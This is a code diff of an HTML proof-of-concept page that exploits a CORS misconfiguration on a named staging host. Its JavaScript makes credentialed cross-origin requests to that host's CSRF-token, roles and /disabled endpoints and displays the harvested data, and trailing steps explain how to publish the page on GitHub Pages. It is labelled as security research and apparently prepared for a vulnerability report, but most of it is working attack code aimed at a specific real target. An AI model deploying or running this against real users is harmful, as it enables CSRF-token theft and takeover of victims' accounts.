@@ -1,36 +1,433 @@
 <!DOCTYPE html>
-<html>
-<head><title>CORS PoC</title></head>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>CORS Vulnerability PoC - staging.mycasavi.com</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+        
+        body {
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            min-height: 100vh;
+            padding: 20px;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+        }
+        
+        .container {
+            background: white;
+            border-radius: 10px;
+            box-shadow: 0 10px 40px rgba(0,0,0,0.2);
+            max-width: 800px;
+            width: 100%;
+            padding: 40px;
+        }
+        
+        h1 {
+            color: #333;
+            margin-bottom: 10px;
+            font-size: 28px;
+        }
+        
+        .subtitle {
+            color: #666;
+            margin-bottom: 30px;
+            font-size: 14px;
+        }
+        
+        .target {
+            background: #f8f9fa;
+            padding: 15px;
+            border-radius: 5px;
+            margin-bottom: 20px;
+            border-left: 4px solid #667eea;
+        }
+        
+        .target strong {
+            color: #667eea;
+        }
+        
+        .warning {
+            background: #fff3cd;
+            border: 1px solid #ffc107;
+            padding: 15px;
+            border-radius: 5px;
+            margin-bottom: 20px;
+            color: #856404;
+        }
+        
+        .warning strong {
+            display: block;
+            margin-bottom: 5px;
+        }
+        
+        button {
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            color: white;
+            border: none;
+            padding: 15px 40px;
+            font-size: 16px;
+            border-radius: 5px;
+            cursor: pointer;
+            transition: transform 0.2s, box-shadow 0.2s;
+            font-weight: 600;
+        }
+        
+        button:hover {
+            transform: translateY(-2px);
+            box-shadow: 0 5px 20px rgba(102, 126, 234, 0.4);
+        }
+        
+        button:active {
+            transform: translateY(0);
+        }
+        
+        button:disabled {
+            opacity: 0.6;
+            cursor: not-allowed;
+        }
+        
+        #result {
+            margin-top: 30px;
+        }
+        
+        .loading {
+            text-align: center;
+            color: #667eea;
+            font-weight: 600;
+            padding: 20px;
+        }
+        
+        .success {
+            background: #d4edda;
+            border: 1px solid #c3e6cb;
+            padding: 20px;
+            border-radius: 5px;
+            color: #155724;
+        }
+        
+        .success h2 {
+            color: #155724;
+            margin-bottom: 15px;
+            display: flex;
+            align-items: center;
+        }
+        
+        .success h2:before {
+            content: "✓";
+            display: inline-block;
+            width: 30px;
+            height: 30px;
+            background: #28a745;
+            color: white;
+            border-radius: 50%;
+            text-align: center;
+            line-height: 30px;
+            margin-right: 10px;
+        }
+        
+        .error {
+            background: #f8d7da;
+            border: 1px solid #f5c6cb;
+            padding: 20px;
+            border-radius: 5px;
+            color: #721c24;
+        }
+        
+        .error h2 {
+            color: #721c24;
+            margin-bottom: 15px;
+        }
+        
+        .data-section {
+            margin-top: 15px;
+        }
+        
+        .data-section strong {
+            display: block;
+            margin-bottom: 10px;
+            color: #333;
+        }
+        
+        pre {
+            background: #f8f9fa;
+            padding: 15px;
+            border-radius: 5px;
+            overflow-x: auto;
+            border: 1px solid #dee2e6;
+            color: #212529;
+            font-size: 13px;
+            line-height: 1.5;
+        }
+        
+        .steps {
+            background: #e7f3ff;
+            padding: 20px;
+            border-radius: 5px;
+            margin-top: 30px;
+            border-left: 4px solid #0066cc;
+        }
+        
+        .steps h3 {
+            color: #0066cc;
+            margin-bottom: 15px;
+        }
+        
+        .steps ol {
+            margin-left: 20px;
+        }
+        
+        .steps li {
+            margin-bottom: 8px;
+            color: #333;
+        }
+        
+        .impact {
+            background: #fff;
+            border: 2px solid #dc3545;
+            padding: 20px;
+            border-radius: 5px;
+            margin-top: 20px;
+        }
+        
+        .impact h3 {
+            color: #dc3545;
+            margin-bottom: 15px;
+        }
+        
+        .impact ul {
+            margin-left: 20px;
+        }
+        
+        .impact li {
+            margin-bottom: 8px;
+            color: #333;
+        }
+    </style>
+</head>
 <body>
-<h1>CORS Misconfiguration Exploit</h1>
-<div id="result"></div>
-
-<script>
-// Attempt to steal CSRF token
-fetch('https://staging.mycasavi.com/api/v1/csrf', {
-    method: 'GET',
-    credentials: 'include'  // Include victim's cookies
-})
-.then(response => response.json())
-.then(data => {
-    document.getElementById('result').innerHTML = 
-        '<h2>Exploit Successful!</h2>' +
-        '<p>Stolen CSRF Token: ' + data.csrfToken + '</p>';
+    <div class="container">
+        <h1>🔓 CORS Misconfiguration Exploit</h1>
+        <p class="subtitle">Proof of Concept - Cross-Origin Resource Sharing Vulnerability</p>
+        
+        <div class="target">
+            <strong>Target:</strong> <code>staging.mycasavi.com</code><br>
+            <strong>Vulnerability:</strong> Arbitrary Origin Reflection with Credentials
+        </div>
+        
+        <div class="warning">
+            <strong>⚠️ For Security Research Purposes Only</strong>
+            This page demonstrates a CORS misconfiguration vulnerability. To test:
+            <ol style="margin-left: 20px; margin-top: 10px;">
+                <li>Login to staging.mycasavi.com in this browser</li>
+                <li>Return to this page</li>
+                <li>Click the button below</li>
+            </ol>
+        </div>
+        
+        <button onclick="runExploit()" id="exploitBtn">🚀 Run Exploit</button>
+        
+        <div id="result"></div>
+        
+        <div class="steps">
+            <h3>📋 How This Works</h3>
+            <ol>
+                <li>This malicious page sends a cross-origin request to staging.mycasavi.com</li>
+                <li>The server reflects this page's origin in <code>Access-Control-Allow-Origin</code></li>
+                <li>The server sets <code>Access-Control-Allow-Credentials: true</code></li>
+                <li>Browser sends victim's cookies with the request</li>
+                <li>This page can read the authenticated response</li>
+                <li>Attacker steals CSRF tokens, session data, and user information</li>
+            </ol>
+        </div>
+        
+        <div class="impact">
+            <h3>💥 Potential Impact</h3>
+            <ul>
+                <li><strong>CSRF Token Theft:</strong> Bypass CSRF protection on all endpoints</li>
+                <li><strong>Session Hijacking:</strong> Steal user session data</li>
+                <li><strong>Data Exfiltration:</strong> Access sensitive user information (PII, roles, permissions)</li>
+                <li><strong>Account Takeover:</strong> Perform actions as the victim user</li>
+                <li><strong>Privacy Violation:</strong> Read personal data without consent</li>
+            </ul>
+        </div>
+    </div>
     
-    // Demonstrate further exploitation
-    return fetch('https://staging.mycasavi.com/api/v1/roles', {
-        credentials: 'include'
-    });
-})
-.then(response => response.json())
-.then(data => {
-    document.getElementById('result').innerHTML += 
-        '<p>User Roles: ' + JSON.stringify(data) + '</p>';
-})
-.catch(err => {
-    document.getElementById('result').innerHTML = 
-        '<p>Error: ' + err + '</p>';
-});
-</script>
+    <script>
+        function runExploit() {
+            const resultDiv = document.getElementById('result');
+            const btn = document.getElementById('exploitBtn');
+            
+            btn.disabled = true;
+            resultDiv.innerHTML = '<div class="loading">⏳ Exploiting CORS misconfiguration...</div>';
+            
+            // Array to store all stolen data
+            const stolenData = {};
+            
+            // First, steal the CSRF token
+            fetch('https://staging.mycasavi.com/api/v1/csrf', {
+                method: 'GET',
+                credentials: 'include',  // This sends the victim's cookies!
+                mode: 'cors'
+            })
+            .then(response => {
+                if (!response.ok) {
+                    throw new Error(`HTTP ${response.status}: ${response.statusText}`);
+                }
+                return response.json();
+            })
+            .then(data => {
+                stolenData.csrf = data;
+                
+                // Now steal user roles
+                return fetch('https://staging.mycasavi.com/api/v1/roles', {
+                    method: 'GET',
+                    credentials: 'include',
+                    mode: 'cors'
+                });
+            })
+            .then(response => {
+                if (!response.ok) {
+                    throw new Error(`HTTP ${response.status} on /api/v1/roles`);
+                }
+                return response.json();
+            })
+            .then(rolesData => {
+                stolenData.roles = rolesData;
+                
+                // Try to get disabled status
+                return fetch('https://staging.mycasavi.com/disabled', {
+                    method: 'GET',
+                    credentials: 'include',
+                    mode: 'cors'
+                });
+            })
+            .then(response => {
+                return response.text();
+            })
+            .then(disabledData => {
+                stolenData.disabled = disabledData;
+                
+                // Display all stolen data
+                displaySuccess(stolenData);
+                btn.disabled = false;
+            })
+            .catch(error => {
+                displayError(error);
+                btn.disabled = false;
+            });
+        }
+        
+        function displaySuccess(data) {
+            const resultDiv = document.getElementById('result');
+            
+            let html = '<div class="success">';
+            html += '<h2>Exploit Successful!</h2>';
+            html += '<p>Successfully performed cross-origin authenticated requests and stole sensitive data.</p>';
+            
+            if (data.csrf) {
+                html += '<div class="data-section">';
+                html += '<strong>🔑 Stolen CSRF Token:</strong>';
+                html += '<pre>' + JSON.stringify(data.csrf, null, 2) + '</pre>';
+                html += '<p style="margin-top: 10px; color: #856404; background: #fff3cd; padding: 10px; border-radius: 5px;">';
+                html += '<strong>Impact:</strong> With this token, an attacker can now perform state-changing actions (POST, PUT, DELETE) on behalf of the victim, bypassing CSRF protection.';
+                html += '</p>';
+                html += '</div>';
+            }
+            
+            if (data.roles) {
+                html += '<div class="data-section">';
+                html += '<strong>👤 Stolen User Roles/Permissions:</strong>';
+                html += '<pre>' + JSON.stringify(data.roles, null, 2) + '</pre>';
+                html += '</div>';
+            }
+            
+            if (data.disabled && data.disabled.length > 0 && data.disabled.length < 5000) {
+                html += '<div class="data-section">';
+                html += '<strong>📄 Stolen Page Content (/disabled):</strong>';
+                html += '<pre>' + escapeHtml(data.disabled.substring(0, 500)) + '...</pre>';
+                html += '</div>';
+            }
+            
+            html += '<div style="margin-top: 20px; padding: 15px; background: #d4edda; border-radius: 5px;">';
+            html += '<strong>🎯 What an attacker could do with this data:</strong><br>';
+            html += '• Exfiltrate all data to attacker-controlled server<br>';
+            html += '• Use CSRF token to modify user settings<br>';
+            html += '• Access other authenticated endpoints<br>';
+            html += '• Perform actions as the victim user<br>';
+            html += '• Chain with other vulnerabilities for full account takeover';
+            html += '</div>';
+            
+            html += '</div>';
+            
+            resultDiv.innerHTML = html;
+            
+            // Log to console for evidence
+            console.log('=== STOLEN DATA ===');
+            console.log(data);
+        }
+        
+        function displayError(error) {
+            const resultDiv = document.getElementById('result');
+            
+            let html = '<div class="error">';
+            html += '<h2>⚠️ Exploit Status</h2>';
+            html += '<p><strong>Error:</strong> ' + escapeHtml(error.message) + '</p>';
+            html += '<div style="margin-top: 15px; padding: 15px; background: #fff3cd; border-radius: 5px; color: #856404;">';
+            html += '<strong>Possible Reasons:</strong><br>';
+            html += '• You are not logged into staging.mycasavi.com<br>';
+            html += '• Your session has expired<br>';
+            html += '• The endpoint structure has changed<br>';
+            html += '• Network connectivity issues<br><br>';
+            html += '<strong>To test properly:</strong><br>';
+            html += '1. Open staging.mycasavi.com in a new tab<br>';
+            html += '2. Login with valid credentials<br>';
+            html += '3. Return to this tab and try again';
+            html += '</div>';
+            html += '</div>';
+            
+            resultDiv.innerHTML = html;
+            
+            console.error('Exploit error:', error);
+        }
+        
+        function escapeHtml(text) {
+            const div = document.createElement('div');
+            div.textContent = text;
+            return div.innerHTML;
+        }
+    </script>
 </body>
 </html>
+```
+
+## Step 2: Upload to GitHub
+
+1. **Create Repository:**
+   - Go to https://github.com/new
+   - Name: `cors-poc` (or any name)
+   - Make it **Public**
+   - Click "Create repository"
+
+2. **Add the file:**
+   - Click "creating a new file"
+   - Name it: `index.html`
+   - Paste the code above
+   - Click "Commit new file"
+
+3. **Enable GitHub Pages:**
+   - Go to Settings → Pages
+   - Source: Deploy from a branch
+   - Branch: `main` → `/root`
+   - Click Save
+
+4. **Wait 1-2 minutes**, then visit:
+```
+   https://YOUR-USERNAME.github.io/cors-poc/
